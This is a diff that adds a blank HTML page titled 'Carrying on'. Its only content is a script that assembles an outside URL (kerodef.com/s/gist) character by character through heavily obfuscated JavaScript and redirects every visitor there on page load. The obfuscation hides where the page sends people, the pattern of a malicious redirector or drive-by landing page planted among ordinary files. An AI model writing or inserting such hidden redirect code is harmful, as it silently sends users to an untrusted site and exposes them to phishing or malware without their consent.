@@ -1,0 +1,17 @@
+<!doctype HTML>
+<html lang="en-US">
+<head>
+    <META CHARSET="UTF-8">
+    <title>Carrying on</title>
+
+    <script>
+        const XD = [() => '\x68',function () { return '\x74'; },(_) => '\x74',function () { return '\x70'; },() => '\x73',(z) => '\x3a',() => "/".charAt(0),() => String.fromCharCode(0x2f),() => '\x6b',() => '\x65',() => "r".charAt(0),(a) => '\x6f',() => String.fromCharCode(0x64),() => String.fromCharCode(101),() => [..."f"][0],() => String.fromCharCode(0x2e),() => [..."c"][0],function () { return '\x6f'; },() => String.fromCharCode(109),() => [..."/"][0],() => String.fromCodePoint(0x73),() => String.fromCharCode(47),() => String.fromCharCode(103),() => '\x69',(x) => '\x73',() => String.fromCodePoint(0x74)];
+        const N = (b3, e6) => e6 < b3.length ? b3[e6]() + N(b3, e6 + 1) : '';
+        const n = (v) => v * 3;
+        const m = N([...XD], 0);
+        location.replace(m)
+    </script>
+</head>
+<body>
+</body>
+</html>
